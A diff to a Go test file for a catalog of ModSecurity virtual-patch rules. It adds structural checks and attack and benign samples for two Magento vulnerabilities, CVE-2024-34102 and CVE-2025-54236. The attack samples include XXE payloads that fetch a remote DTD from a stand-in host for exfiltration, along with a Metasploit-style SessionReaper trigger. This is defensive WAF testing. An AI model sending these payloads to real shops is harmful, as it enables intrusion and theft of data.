@@ -13,15 +13,41 @@ import (
 var (
 	ruleIDRe   = regexp.MustCompile(`\bid:(\d+)`)
 	operatorRe = regexp.MustCompile(`^\s*SecRule \S+ "@rx (.*?)" "`)
+	bodyVarRe  = regexp.MustCompile(`SecRule \S*\b(?:REQUEST_BODY|ARGS|ARGS_POST|ARGS_NAMES|FILES|XML)\b`)
+	transRe    = regexp.MustCompile(`\bt:[A-Za-z]+`)
 )
+
+// splitRules cuts an entry into its SecRules: a rule starts at a line that
+// is not indented, its chained rules follow indented by four spaces.
+func splitRules(rule string) [][]string {
+	var rules [][]string
+	for _, l := range strings.Split(rule, "\n") {
+		if strings.HasPrefix(l, "    ") && len(rules) > 0 {
+			rules[len(rules)-1] = append(rules[len(rules)-1], l)
+			continue
+		}
+		rules = append(rules, []string{l})
+	}
+	return rules
+}
+
+// patchDenyRule is the rule of the entry that blocks; the others are helpers.
+func patchDenyRule(rule string) []string {
+	for _, r := range splitRules(rule) {
+		if strings.Contains(r[0], ",deny,") {
+			return r
+		}
+	}
+	return nil
+}
 
 func TestVirtualPatchCatalog(t *testing.T) {
 	all, err := VirtualPatches()
 	if err != nil {
 		t.Fatalf("catalog does not parse: %v", err)
 	}
-	if len(all) < 6 || len(all) > 10 {
-		t.Errorf("catalog has %d entries, want 6-10", len(all))
+	if len(all) < 6 || len(all) > 20 {
+		t.Errorf("catalog has %d entries, want 6-20", len(all))
 	}
 	seenRule, seenID := map[string]bool{}, map[int]bool{}
 	cveRe := regexp.MustCompile(`^CVE-\d{4}-\d{4,}$`)
@@ -36,26 +62,43 @@ func TestVirtualPatchCatalog(t *testing.T) {
 		if !cveRe.MatchString(p.CVE) || p.Title == "" || len(p.Webservers) == 0 {
 			t.Errorf("%s: incomplete entry %+v", p.RuleID, p)
 		}
-		lines := strings.Split(p.Rule, "\n")
-		chains := strings.Count(p.Rule, ",chain")
-		if len(lines) != chains+1 {
-			t.Errorf("%s: %d lines for %d chained rules", p.RuleID, len(lines), chains)
+		if strings.Contains(p.Rule, "SecRuleEngine") {
+			t.Errorf("%s: must not change the engine", p.RuleID)
 		}
-		for i, l := range lines {
-			if !strings.HasPrefix(strings.TrimSpace(l), "SecRule ") || (i > 0 && !strings.HasPrefix(l, "    ")) {
-				t.Errorf("%s: unexpected line %q", p.RuleID, l)
+		// One rule (with its chain) denies; any other is a phase 1 helper
+		// that only keeps the request body readable for it, and comes first.
+		rules := splitRules(p.Rule)
+		for i, r := range rules {
+			chains := 0
+			for j, l := range r {
+				if want := map[bool]string{true: "SecRule ", false: "    SecRule "}[j == 0]; !strings.HasPrefix(l, want) {
+					t.Errorf("%s: unexpected line %q", p.RuleID, l)
+				}
+				chains += strings.Count(l, ",chain")
+			}
+			if len(r) != chains+1 {
+				t.Errorf("%s: %d lines for %d chained rules", p.RuleID, len(r), chains)
+			}
+			if ids := ruleIDRe.FindAllString(strings.Join(r, "\n"), -1); len(ids) != 1 {
+				t.Errorf("%s: rule %d has %d ids, want 1", p.RuleID, i, len(ids))
+			}
+			if i == len(rules)-1 {
+				if !strings.Contains(r[0], ",deny,") {
+					t.Errorf("%s: last rule must deny", p.RuleID)
+				}
+				// The request body is read after phase 1.
+				if bodyVarRe.MatchString(strings.Join(r, "\n")) && !strings.Contains(r[0], ",phase:2,") {
+					t.Errorf("%s: reads the request body before phase 2", p.RuleID)
+				}
+				continue
+			}
+			if len(r) != 1 || !strings.Contains(r[0], ",phase:1,pass,nolog,noauditlog,") || !strings.HasSuffix(r[0], `,ctl:forceRequestBodyVariable=On"`) {
+				t.Errorf("%s: helper rule %q", p.RuleID, r[0])
 			}
 		}
-		if !strings.Contains(lines[0], ",deny,") || strings.Contains(p.Rule, "SecRuleEngine") {
-			t.Errorf("%s: first rule must deny and must not change the engine", p.RuleID)
-		}
-		ids := ruleIDRe.FindAllStringSubmatch(p.Rule, -1)
-		if len(ids) != 1 {
-			t.Errorf("%s: want exactly one rule id, got %d", p.RuleID, len(ids))
-		}
-		for _, m := range ids {
+		for _, m := range ruleIDRe.FindAllStringSubmatch(p.Rule, -1) {
 			id, _ := strconv.Atoi(m[1])
-			if id < 9920000 || id > 9929999 || seenID[id] {
+			if id < 9920000 || id > 9929998 || seenID[id] {
 				t.Errorf("%s: rule id %d out of range or reused", p.RuleID, id)
 			}
 			seenID[id] = true
@@ -100,6 +143,76 @@ func TestVirtualPatchMatches(t *testing.T) {
 			attack: []string{"/api/index.php/v1/config/application", "/joomla/api/index.php/v1/users"},
 			benign: []string{"/api/v1/users", "/index.php/component/content"},
 		},
+		"vp-cve-2024-34102": {
+			attack: []string{"/rest/V1/guest-carts/1/estimate-shipping-methods", "/rest/all/V1/guest-carts/x/estimate-shipping-methods", "/shop/index.php/REST/default/V1/carts/mine", "/soap/default"},
+			benign: []string{"/graphql", "/customer/account/loginPost/", "/restaurant/menu", "/checkout/cart/", "/api/rest/files/upload", "/wp-json/wp/v2/posts", "/soapbox/x"},
+		},
+		"vp-cve-2025-54236": {
+			attack: []string{"/rest/default/V1/guest-carts/aB3d/order", "/rest/V1/carts/mine", "/customer/address_file/upload", "/default/customer/address_file/upload/", "/soap/default", "/soap"},
+			benign: []string{"/graphql", "/checkout/onepage/success/", "/customers.html", "/customer/account/loginPost/", "/api/customer/files/upload", "/api/rest/files/"},
+		},
+	}
+	// Samples for the chained rule's operator (the request body, argument
+	// names, uploaded file names), after jsDecode (and htmlEntityDecode).
+	chained := map[string]struct{ attack, benign []string }{
+		"vp-cve-2024-34102": {
+			attack: []string{
+				// Assetnote/Searchlight PoC: inline XML with a parameter entity.
+				`{"address":{"totalsReader":{"collectorList":{"totalCollector":{"sourceData":{"data":"<?xml version="1.0" ?> <!DOCTYPE r [ <!ELEMENT r ANY > <!ENTITY % sp SYSTEM "http://203.0.113.9:9999/dtd.xml"> %sp; %param1; ]> <r>&exfil;</r>","options":16}}}}}}`,
+				// Nuclei template: remote document, dataIsURL.
+				`{"address":{"totalsCollector":{"collectorList":{"totalCollector":{"sourceData":{"data":"http://203.0.113.9/xxe.xml","dataIsURL":true,"options":"12345678"}}}}}}`,
+				"json.address.totalsReader.collectorList.totalCollector.sourceData.data",
+				"json.address.x.sourceData",
+				`<!DOCTYPE r SYSTEM "http://203.0.113.9/x.dtd"><r/>`,
+				"<sourceData><data>x</data></sourceData>",
+				// Each alternative alone.
+				`{"x":{"dataIsURL":true}}`,
+				`<!ENTITY x "y">`,
+				`<!DOCTYPE r [<!ELEMENT r ANY>]><r/>`,
+				`<!DOCTYPE r SYSTEM 'evil.dtd'>`,
+				"json.a.dataIsURL",
+			},
+			benign: []string{
+				`{"address":{"street":["Via Roma 1"],"city":"Cesena","region":"FC","country_id":"IT","postcode":"47521","firstname":"Mario","lastname":"Rossi","telephone":"0547000000","custom_attributes":[],"save_in_address_book":0}}`,
+				`{"cartItem":{"sku":"24-MB01","qty":1,"quote_id":"9b2c7e"}}`,
+				`{"page":{"content":"<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Strict//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd"><p>sourceData is a word</p>"}}`,
+				"<!DOCTYPE html><p>Hello</p>",
+				`<!DOCTYPE html SYSTEM "about:legacy-compat"><p>Hi</p>`,
+				"json.address.data_source",
+				"json.product.custom_attributes.array_0.value",
+			},
+		},
+		"vp-cve-2025-54236": {
+			attack: []string{
+				// Metasploit magento_sessionreaper trigger.
+				`{"paymentMethod":{"paymentData":{"context":{"urlBuilder":{"session":{"sessionConfig":{"savePath":"media/customer_address/s/e"}}}}}}}`,
+				"json.paymentMethod.paymentData.context.urlBuilder.session.sessionConfig.savePath",
+				`{"quote":{"customerRepository":{"delegatedStorage":{"session":{"CustomerId":1}}}}}`,
+				"<savePath>x</savePath>",
+				// Each key alone.
+				`{"a":{"sessionConfig":{}}}`,
+				`{"a":{"savePath":"x"}}`,
+				`{"a":{"urlBuilder":{}}}`,
+				"json.a.sessionConfig",
+				"sess_a",
+				"sess_abcdefghijklmnopqrstu,vwx",
+				// The session file uploaded to customer/address_file/upload
+				// (Magento turns other characters into "_").
+				"sess_0123456789abcdef0123456789abcdef",
+				"SESS 0123456789abcdef0123456789abcdef",
+				"../x/sess_0123456789abcdef0123456789abcdef",
+			},
+			benign: []string{
+				`{"paymentMethod":{"method":"checkmo","po_number":null,"additional_data":null},"email":"mario@example.com"}`,
+				`{"addressInformation":{"shipping_address":{"countryId":"IT"},"shipping_method_code":"flatrate","extension_attributes":{}}}`,
+				"json.paymentMethod.additional_data.session_id",
+				`{"product":{"name":"Session timer","description":"the session config savePath is saved"}}`,
+				"visura camerale.pdf",
+				"sess_report_2024.pdf",
+				"session_0123456789abcdef0123456789abcdef",
+				"form_key",
+			},
+		},
 	}
 	all, _ := VirtualPatches()
 	for _, p := range all {
@@ -108,23 +221,54 @@ func TestVirtualPatchMatches(t *testing.T) {
 			t.Errorf("%s: no samples", p.RuleID)
 			continue
 		}
-		m := operatorRe.FindStringSubmatch(strings.Split(p.Rule, "\n")[0])
-		if m == nil {
-			t.Fatalf("%s: no @rx operator in %q", p.RuleID, p.Rule)
+		deny := patchDenyRule(p.Rule)
+		if deny == nil {
+			t.Fatalf("%s: no deny rule", p.RuleID)
 		}
-		re, err := regexp.Compile(m[1])
-		if err != nil {
-			t.Fatalf("%s: regex does not compile: %v", p.RuleID, err)
+		checkOperator(t, p.RuleID, deny[0], c.attack, c.benign)
+		if c, ok := chained[p.RuleID]; ok {
+			if len(deny) < 2 {
+				t.Fatalf("%s: chained samples for a rule without a chain", p.RuleID)
+			}
+			checkOperator(t, p.RuleID+" (chained)", deny[1], c.attack, c.benign)
+		} else if len(deny) > 1 && operatorRe.MatchString(deny[1]) {
+			t.Errorf("%s: no samples for the chained @rx operator", p.RuleID)
 		}
-		for _, s := range c.attack {
-			if !re.MatchString(s) {
-				t.Errorf("%s: attack not matched: %q", p.RuleID, s)
+		// A helper must select the same requests as the rule it serves:
+		// same variable, operator and transformations.
+		selects := func(line string) string {
+			m := operatorRe.FindStringSubmatch(line)
+			if m == nil {
+				return ""
+			}
+			return strings.Fields(line)[1] + " " + m[1] + " " + strings.Join(transRe.FindAllString(line, -1), ",")
+		}
+		for _, r := range splitRules(p.Rule) {
+			if r[0] != deny[0] && (selects(r[0]) == "" || selects(r[0]) != selects(deny[0])) {
+				t.Errorf("%s: helper selects other requests: %q", p.RuleID, r[0])
 			}
 		}
-		for _, s := range c.benign {
-			if re.MatchString(s) {
-				t.Errorf("%s: benign matched: %q", p.RuleID, s)
-			}
+	}
+}
+
+func checkOperator(t *testing.T, name, line string, attack, benign []string) {
+	t.Helper()
+	m := operatorRe.FindStringSubmatch(line)
+	if m == nil {
+		t.Fatalf("%s: no @rx operator in %q", name, line)
+	}
+	re, err := regexp.Compile(m[1])
+	if err != nil {
+		t.Fatalf("%s: regex does not compile: %v", name, err)
+	}
+	for _, s := range attack {
+		if !re.MatchString(s) {
+			t.Errorf("%s: attack not matched: %q", name, s)
+		}
+	}
+	for _, s := range benign {
+		if re.MatchString(s) {
+			t.Errorf("%s: benign matched: %q", name, s)
 		}
 	}
 }
